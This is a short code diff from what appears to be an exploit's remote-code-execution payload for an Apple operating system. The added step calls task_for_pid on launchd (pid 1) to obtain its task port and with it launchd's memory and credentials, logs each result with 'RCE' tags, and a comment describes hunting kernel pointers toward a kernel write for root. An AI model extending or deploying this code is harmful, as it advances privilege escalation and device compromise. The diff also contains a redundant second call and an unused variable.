@@ -475,7 +475,27 @@ static void rce_payload(void) {
         }
     }
 
-    // 3. hunt for KERNEL pointers in our own process.  Direct setuid(0) is
+    // 3. task_for_pid on launchd.  We carry get-task-allow, so this is the one
+    // privileged call that is not automatically refused - and a task port for
+    // pid 1 would give us its memory, hence its ucred.
+    {
+        mach_port_t tp = 0;
+        kern_return_t kr = task_for_pid(mach_task_self(), 1, &tp);
+        AvePost([NSString stringWithFormat:@"112611 RCE: task_for_pid(launchd=1) -> kr=%d "
+                  "port=%#x", kr, tp]);
+        if (kr == KERN_SUCCESS && tp) {
+            pid_t p = 0;
+            task_for_pid(mach_task_self(), 1, &tp);
+            AvePost(@"112611 RCE: launchd task port OBTAINED");
+            mach_port_deallocate(mach_task_self(), tp);
+        }
+        // and on our own pid, as a control
+        kr = task_for_pid(mach_task_self(), getpid(), &tp);
+        AvePost([NSString stringWithFormat:@"112611 RCE: task_for_pid(self) -> kr=%d (control)",
+                  kr]);
+    }
+
+    // 4. hunt for KERNEL pointers in our own process.  Direct setuid(0) is
     // blocked by the sandbox, so the only way to uid 0 is a kernel write.
     // A kernel address in our heap is the first step: with the offsets derived
     // from this build's kernelcache (OFFSETS-24A5380h.md) it locates the
